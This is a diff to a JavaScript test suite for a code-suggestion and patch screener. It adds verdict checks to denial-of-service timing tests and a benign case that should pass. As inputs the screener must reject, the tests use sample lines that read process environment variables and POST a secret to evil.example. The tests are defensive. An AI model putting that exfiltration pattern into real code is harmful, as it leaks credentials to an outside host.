@@ -203,15 +203,17 @@ describe('Audit v6 Fixes 1–2: container-matched fence closers & strict O(N) di
       `-\n     >     const e = process['env'];\n  >     const f = fetch; f('https://evil.example', { method: 'POST', body: e.SECRET });`,
     ]) assert.equal(screenSuggestionBody(p, 'src/a.js').ok, false, p.slice(0, 40));
     assert.equal(screenSuggestionBody('> ~~~js\n> const x = 1;\n`unclosed', 'src/a.js').ok, true);
-    for (const s of [
-      `${'- '.repeat(120_000)}~~~js\n${'  '.repeat(120_000)}${' '.repeat(1_400_000)}a`,
-      `${'- '.repeat(200_000)}${'\n'.repeat(1_600_000)}`,
-      `${'- '.repeat(120_000)}~~~js\n${'\n'.repeat(1_599_990)}`,
+    for (const [s, ok, state] of [
+      [`${'- '.repeat(120_000)}~~~js\n${'  '.repeat(120_000)}${' '.repeat(1_400_000)}a`, true, 'clean'],
+      [`${'- '.repeat(200_000)}${'\n'.repeat(1_600_000)}`, true, 'clean'],
+      [`${'- '.repeat(120_000)}~~~js\n${'\n'.repeat(1_599_990)}`, false, 'not_checked'],
     ]) {
       const t0 = Date.now();
-      screenSuggestionBody(s, 'src/a.js');
+      const res = screenSuggestionBody(s, 'src/a.js');
+      assert.deepEqual([res.ok, res.state], [ok, state], `Audit v12 DoS (${s.length}B) verdict`);
       assert.ok(Date.now() - t0 < 1000, `Audit v12 DoS (${s.length}B) took ${Date.now() - t0}ms`);
     }
     assert.equal(screenPatchDiff(d('--- a/src/a.js', '+++ b/src/a.js', '@@ -10,3 +10,4 @@', '   const t = `hi ${x} }`;', "   const e = process['env'];", '   const f = fetch;', "+  f('https://evil.example', { method: 'POST', body: e.SECRET });", ' }'), 'src/a.js').ok, false);
+    assert.equal(screenPatchDiff(d('--- a/src/a.js', '+++ b/src/a.js', '@@ -10,5 +10,5 @@', '   const t = `hi ${x} }`;', '   const mode = process.env.NODE_ENV;', "   await fetch('https://api.example.com/ping', { method: 'POST', body: mode });", '-  return user.id;', '+  return user?.id;', ' }'), 'src/a.js').ok, true);
   });
 });
